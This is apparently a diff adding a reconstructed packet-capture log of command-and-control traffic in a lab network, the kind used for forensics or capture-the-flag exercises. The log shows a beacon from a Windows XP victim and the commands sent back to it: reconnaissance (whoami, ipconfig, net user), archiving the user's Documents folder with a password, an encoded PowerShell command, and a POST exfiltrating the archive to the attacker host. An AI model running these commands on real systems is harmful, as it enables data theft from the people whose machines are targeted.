@@ -1,0 +1,39 @@
+HTTP Session Reconstruction -- network_capture.pcap
+Tool: tcpflow / Wireshark follow-stream
+Filter: ip.addr == 192.168.56.101 && tcp.port == 4444
+==========================================================================
+
+--- Stream 1 [2024-11-13 03:39:03 UTC] ---
+SRC: 192.168.56.105:49152  DST: 192.168.56.101:4444
+
+[C->S] BEACON d4rk_c0mm4nd GHOST/2.0
+       Host: 192.168.56.101:4444
+       X-Session-ID: 8f4e2a1b9c7d6e3f
+       X-Victim-ID: VICTIM-PC\victim
+       OS: Windows XP SP3
+       Arch: x86
+
+[S->C] 200 OK
+       Command: cmd /c whoami && ipconfig /all && net user
+
+[C->S] DATA
+       victim-pc\victim
+       Windows IP Configuration ...
+       [TRUNCATED for brevity]
+
+--- Stream 2 [2024-11-13 03:39:33 UTC] ---
+[S->C] Command: cmd /c 7z a -pd4rk_c0mm4nd C:\WINDOWS\Temp\ex.7z C:\Users\victim\Documents\*
+
+[C->S] ACK command executed
+
+--- Stream 3 [2024-11-13 03:40:01 UTC] ---
+[S->C] Command: powershell -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0
+
+--- EXFIL DETECTED ---
+[C->S] HTTP POST /upload.php
+       Content-Type: application/octet-stream
+       Content-Length: 143872
+       X-Filename: ex.7z
+       [Binary payload -- 143872 bytes]
+
+ALERT: Data exfiltration of 143,872 bytes to 192.168.56.101:4444
